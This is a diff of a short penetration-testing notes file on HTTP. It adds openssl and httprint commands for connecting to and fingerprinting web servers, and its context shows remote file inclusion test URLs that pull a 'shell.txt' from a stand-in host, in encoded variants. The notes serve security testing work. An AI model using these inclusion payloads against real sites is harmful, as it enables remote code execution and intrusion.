@@ -1,10 +1,28 @@
-General Notes
+HTTP General Notes
 
 
-## Step 1: ALWAYS LOOK AT THE SOURCE CODE OF THE WEBPAGE!
+### Step 1: ALWAYS LOOK AT THE SOURCE CODE OF THE WEBPAGE!
+
+### Manual Connect
+Using **openssl** to connect to a webserver (HTTPS):
+
+```
+openssl s_client -connect hack.me:443 [-debug] [-state] [-quiet]
+```
+
+- Debug flag optional.
+- State is optional - prints the state of the handshake.
+- Quiet is optional. 
+
+Using **Httprint** to identify web servers:
+`httprint -P0 -h <target hosts> -s <signature file>`
+
+- `-P0`  to avoid pinging the host first
+- `-h` the list of hosts (IP addresses/IP range)
+- `-s` signature file to use
 
 
-## Web App Scanners
+### Web App Scanners
 
 Nikto: 
 
@@ -55,7 +73,7 @@ Other Tools:
 - Joomscan
 
 
-## Testing for LFI: 
+### Testing for LFI: 
 
 https://www.exploit-db.com/docs/english/40992-web-app-penetration-testing---local-file-inclusion-(lfi).pdf
 
@@ -93,12 +111,12 @@ Windows:
 ```
 
 
-## Testing for RFI: 
+### Testing for RFI: 
 
 http://example.com/index.php?page=http://callback.com/shell.txt
 http://example.com/index.php?page=http://callback.com/shell.txt%00
 http://example.com/index.php?page=http:%252f%252fcallback.com%252fshell.txt
 
-## Resources
+### Resources
 
 - Turning LFI to RFI: https://l.avala.mp/?p=241
